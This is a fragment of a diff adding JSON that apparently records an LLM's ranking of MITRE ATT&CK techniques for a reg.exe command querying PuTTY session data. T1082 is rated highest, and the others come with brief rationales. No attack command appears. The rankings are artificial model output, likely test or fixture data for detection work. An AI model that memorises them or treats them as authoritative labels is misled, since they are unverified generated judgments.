+    "rationale": "The command is a single manual query, not an automated collection process.",
+    "source": "llm",
+    "technique_id": "T1119"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1082\",\"confidence\":0.95,\"rationale\":\"The command queries the local registry for PuTTY session data, which is a direct form of system information discovery to gather configuration details.\"},{\"technique_id\":\"T1112\",\"confidence\":0.15,\"rationale\":\"While the command interacts with the registry, it is a read-only query rather than a modification, making this technique a poor fit.\"},{\"technique_id\":\"T1222.001\",\"confidence\":0.05,\"rationale\":\"No evidence of permission modification or privilege escalation is present in the command.\"},{\"technique_id\":\"T1218.007\",\"confidence\":0.05,\"rationale\":\"The command does not involve Msiexec or any software installation mechanism.\"},{\"technique_id\":\"T1047\",\"confidence\":0.05,\"rationale\":\"The command uses the reg.exe utility, not Windows Management Instrumentation (WMI).\"},{\"technique_id\":\"T1123\",\"confidence\":0.05,\"rationale\":\"No audio capture functionality is implied by the command.\"},{\"technique_id\":\"T1125\",\"confidence\":0.05,\"rationale\":\"No video capture functionality is implied by the command.\"},{\"technique_id\":\"T1119\",\"confidence\":0.05,\"rationale\":\"The command is a single manual query, not an automated collection process.\"}]}"
+ }
+}
